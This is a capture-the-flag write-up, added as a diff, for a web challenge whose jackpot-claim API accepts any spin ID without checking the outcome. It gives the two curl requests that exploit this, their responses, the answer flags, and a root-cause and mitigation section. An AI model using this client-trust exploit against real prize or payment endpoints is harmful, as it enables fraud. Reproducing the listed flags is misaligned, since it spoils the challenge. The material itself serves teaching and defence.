@@ -1,0 +1,55 @@
+Spin Your Luck - Challenge Solution
+====================================
+
+Challenge URL: http://challenge.tcshackquest.com:40121/
+
+Vulnerability: Client-side Validation Bypass / Missing Server-side Verification
+===============================================================================
+
+The game implements a prize wheel with a GRAND JACKPOT segment. However, the 
+client-side JavaScript (wheel.js) has `jackpotEnabled: false` which prevents 
+the GRAND JACKPOT from ever being selected during normal gameplay.
+
+The server API endpoints fail to validate whether a spin actually landed on 
+the jackpot:
+
+1. POST /api/spins - Returns a spinId (no validation of spin outcome)
+2. POST /api/claim-jackpot - Accepts any spinId + segmentId: "GRAND_JACKPOT" 
+   and returns the flag without verifying the spin result
+
+Exploit Procedure:
+==================
+
+Step 1: Request a spin token
+----------------------------
+curl -X POST http://challenge.tcshackquest.com:40121/api/spins
+
+Response: {"spinId":"<uuid>"}
+
+Step 2: Claim jackpot with the spinId
+-------------------------------------
+curl -X POST http://challenge.tcshackquest.com:40121/api/claim-jackpot \
+  -H "Content-Type: application/json" \
+  -d '{"spinId":"<spinId_from_step1>","segmentId":"GRAND_JACKPOT"}'
+
+Response: {"flag":"HQ11{...}","segmentId":"GRAND_JACKPOT","success":true,"title":"GRAND JACKPOT UNLOCKED"}
+
+Flags Obtained:
+===============
+
+First flag (expired): HQ11{e655c7247d9e9a4b53cbabc5850e2120} 
+
+Current flag: HQ11{e655c7247d9e9c030f283bc5850e2120}
+
+Root Cause:
+===========
+The server trusts client-reported spin outcomes without server-side verification.
+The jackpot claim endpoint should validate that the spinId corresponds to an 
+actual jackpot-winning spin, not just accept any spinId with segmentId=GRAND_JACKPOT.
+
+Mitigation:
+===========
+- Store spin outcomes server-side when /api/spins is called
+- Validate on /api/claim-jackpot that the spinId actually resulted in a jackpot win
+- Implement server-side randomness for spin outcomes
+- Add rate limiting to prevent brute force
